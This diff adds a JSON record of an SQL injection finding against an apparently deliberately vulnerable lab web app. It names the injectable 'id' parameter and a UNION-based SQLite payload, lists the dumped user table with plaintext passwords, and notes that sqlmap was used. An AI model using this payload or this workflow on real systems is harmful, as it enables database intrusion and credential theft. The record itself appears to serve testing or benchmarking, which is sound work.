@@ -1,0 +1,29 @@
+{
+  "target": "http://gateway:8080 (ORIGINAL, via gateway)",
+  "captured": "2026-11-01",
+  "entry_path": "/index.php",
+  "routes": {
+    "dispatch_param": "page",
+    "values": ["home", "lookup", "guestbook"]
+  },
+  "params": {
+    "lookup": ["id"],
+    "guestbook_post": ["body"]
+  },
+  "injection": {
+    "point": "GET param 'id' on page=lookup",
+    "sink": "SELECT first_name,last_name FROM users WHERE id='<id>' (string-concatenated)",
+    "technique": "UNION query (SQLite), 2 columns",
+    "working_payload": "page=lookup&id=1' UNION ALL SELECT NULL,CHAR(...)-- -",
+    "dbms": "SQLite"
+  },
+  "exfiltrated": {
+    "table": "users",
+    "rows": [
+      {"id":1,"username":"admin","password":"admin","first_name":"Adam","last_name":"Admin"},
+      {"id":2,"username":"gordonb","password":"abc123","first_name":"Gordon","last_name":"Brown"},
+      {"id":3,"username":"smithy","password":"password","first_name":"Bob","last_name":"Smith"}
+    ]
+  },
+  "cost": {"wallclock_seconds": 2, "http_requests": 35, "tool": "sqlmap 1.10.11"}
+}
